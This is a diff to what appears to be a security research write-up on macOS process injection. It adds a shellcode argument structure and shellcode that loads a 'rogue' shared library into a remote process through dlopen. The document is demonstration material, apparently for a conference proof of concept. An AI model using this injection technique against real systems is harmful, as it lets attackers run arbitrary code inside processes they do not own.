@@ -376,6 +376,31 @@ Accomplishing this is not difficult now that we have the symbols of libraries lo
 
         ...
 
+We can adjust the structure of ShellcodeArgs to provide the path to the rogue library we wish to load
+
+    typedef struct _ShellcodeArgs
+    {
+         DlOpen_t pDlopen;
+
+         ...
+    
+        char path[76] = "/Users/test/Desktop/hushcon_poc_build/build/Debug/libSharedObjectPayload.so";
+        char modS[28] = "Path: %s loaded at 0x%llx\n";
+    } ShellcodeArgs;
+
+The shellcode which will execute in the remote process will look like this...
+
+    void Shellcode(void)
+    {    
+         ShellcodeArgs* pArgs = (ShellcodeArgs*)(SHELLCODEARGS_SIGNATURE);
+
+        void* pLoadedModule = pArgs->pDlopen(pArgs->path, RTLD_NOW);
+    
+        pArgs->pPrintf(pArgs->modS, pArgs->path, pLoadedModule);
+    
+        while (true) { }
+    }
+
 ### Demo 3
 #### What It Does
 ## References
